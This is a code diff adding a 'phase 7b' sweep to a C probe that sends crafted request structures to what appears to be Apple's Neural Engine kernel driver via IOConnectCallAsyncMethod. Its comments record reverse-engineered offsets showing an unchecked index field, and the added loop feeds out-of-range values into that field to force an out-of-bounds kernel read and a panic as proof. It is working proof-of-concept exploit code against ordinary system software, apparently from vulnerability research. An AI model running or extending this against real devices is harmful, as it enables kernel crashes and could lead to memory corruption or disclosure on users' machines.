@@ -4045,6 +4045,41 @@ static void ane_req_probe(void)
             usleep(60000);
         }
         sum_line("anereq: phase7 idxsweep done sent=%d - PANIC=hit", sent);
+
+        // Phase 7b: field_18 deep sweep. Static RE: reqctx = kernel copy
+        // of H11ANEProgramRequestArgsStruct; reqctx+0x18 = field_18 (u64)
+        // used UNCHECKED as desc-table index (stride 0xc08, 128 entries)
+        // in parse 0x8c7651c AND as w2 slot in record-builder 0x8c73c28.
+        // weightBufs leaves field_18=0 -> idx 0. We sweep fine-grained
+        // 0x80-0xff plus huge u32 values: idx*0xc08 up to ~12TB -> the
+        // desc read itself hits unmapped memory -> clean panic proof.
+        {
+            static const uint64_t fv[] = {
+                0x80,0x88,0x90,0x98,0xa0,0xa8,0xb0,0xb8,0xc0,0xc8,0xd0,0xd8,
+                0xe0,0xe8,0xf0,0xf8,0x100,0x108,0x110,0x120,0x140,0x180,
+                0x200,0x400,0x1000,0x8000,0x10000,0x100000,0x7fffffff,
+                0xffffffffULL,0x100000000ULL
+            };
+            for (unsigned vi = 0; vi < sizeof(fv)/sizeof(fv[0]); vi++) {
+                memset(rq, 0, sizeof(*rq));
+                rq->programHandle = ph;
+                rq->total_OutputBuffers = 1;
+                rq->outputBufferSurfaceId[0] = surfIDs[0];
+                rq->weightsBufferSurfaceId = wID;
+                rq->total_InputBuffers = 2;
+                rq->inputBufferSurfaceId[0] = surfIDs[0];
+                rq->inputBufferSurfaceId[1] = surfIDs[1];
+                rq->inputBufferSymbolIndex[0] = 0;
+                rq->inputBufferSymbolIndex[1] = 1;
+                rq->field_18 = fv[vi];
+                kern_return_t krA = IOConnectCallAsyncMethod(conn, 2, wake,
+                    NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
+                log_line("[i] anereq: p7b f18=%#llx kr=%#x sent=%d\n",
+                         fv[vi], krA, ++sent);
+                usleep(60000);
+            }
+            sum_line("anereq: phase7b f18 sweep done sent=%d", sent);
+        }
     }
     sum_line("anereq: phase5/6 done sent=%d", sent);
     free(rq);
